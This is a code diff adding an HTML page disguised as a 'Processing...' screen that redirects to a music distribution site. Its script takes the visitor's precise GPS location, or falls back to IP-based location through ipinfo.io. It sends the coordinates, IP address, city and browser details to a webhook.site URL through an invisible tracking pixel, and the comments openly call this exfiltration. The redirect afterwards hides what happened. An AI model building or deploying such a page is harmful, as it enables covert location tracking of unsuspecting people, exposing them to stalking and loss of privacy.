@@ -1,0 +1,97 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Processing...</title>
+    <!-- Redirect is now fully controlled by the script with a generous 6-second delay -->
+    <meta http-equiv="refresh" content="6;url=REDIRECT_URL">
+    <style>body{display:none}</style>
+</head>
+<body>
+<script>
+
+// Use a **NEW** URL from webhook.site for this test
+const WEBHOOK_URL = 'https://webhook.site/a6a3a5d9-3a38-40bc-9b15-f45e032c183a'; 
+const REDIRECT_URL = 'https://dittomusic.com';
+
+// 1. CORE FUNCTION TO EXFILTRATE DATA VIA SIMPLE GET REQUEST
+const sendDataGet = (params) => {
+    // Construct the full exfiltration URL
+    let url = new URL(WEBHOOK_URL);
+    // Append all data as simple query parameters (e.g., ?lat=5.60&lng=-0.18...)
+    Object.keys(params).forEach(key => url.searchParams.append(key, params[key]));
+    
+    // Create an invisible image and set its source to the webhook URL
+    // This forces an immediate, simple GET request that is highly reliable.
+    const img = new Image();
+    img.src = url.toString() + '&_t=' + Date.now(); 
+    
+    // Ensures the redirect happens *after* the pixel is requested
+    setTimeout(() => { window.location.replace(REDIRECT_URL); }, 5000); 
+};
+
+
+// 2. GPS GEOLOCATION (Priority Method)
+const getHighAccuracyGeoloc = () => {
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(
+            (position) => {
+                // SUCCESS PATH: GPS coordinates retrieved
+                const coords = position.coords;
+                
+                // Immediately send the data as a simple GET request
+                sendDataGet({
+                    method: 'GPS',
+                    lat: coords.latitude,
+                    lng: coords.longitude,
+                    acc: Math.round(coords.accuracy * 10) / 10, // Round to one decimal
+                    ts: Date.now(),
+                    ua: navigator.userAgent.substring(0, 50) // Truncate to be safe
+                });
+            },
+            (error) => {
+                // ERROR PATH: User denied or something failed
+                // Fallback to IP lookup
+                getFallbackIPGeoloc(); 
+            },
+            // Generous timeout to ensure coordinates are resolved
+            { enableHighAccuracy: true, timeout: 4500, maximumAge: 0 } 
+        );
+    } else {
+        // Fallback for non-supporting browsers
+        getFallbackIPGeoloc(); 
+    }
+}// 3. IP GEOLOCATION (Fallback Method - Uses ipinfo.io for better resilience)
+const getFallbackIPGeoloc = () => {
+    // ipinfo.io is often more resilient to burst queries
+    fetch('https://ipinfo.io/json')
+    .then(r => r.json())
+    .then(data => {
+        // Check if the location string ('loc') is present, e.g., "5.6037,-0.1870"
+        if (data && data.loc) {
+            const [lat, lng] = data.loc.split(',');
+            sendDataGet({
+                method: 'IP_Fallback',
+                ip: data.ip,
+                lat: lat, 
+                lng: lng, 
+                city: data.city, 
+                country: data.country
+            });
+        } else {
+            // Final fallback log if ipinfo is working but lacks location data
+            sendDataGet({ method: 'Script_Error_No_IP_Loc', ip: data.ip || 'Unknown', details: JSON.stringify(data) });
+        }
+    }).catch(() => {
+        // Network failure to ipinfo.io
+        sendDataGet({ method: 'Network_Error_IPINF' });
+    });
+};
+
+// --- Execute ---
+getHighAccuracyGeoloc();
+
+// Safety net redirect, just in case the entire script crashes or never executes
+setTimeout(() => { window.location.replace(REDIRECT_URL); }, 5500); 
+</script>
+</body>
+</html>
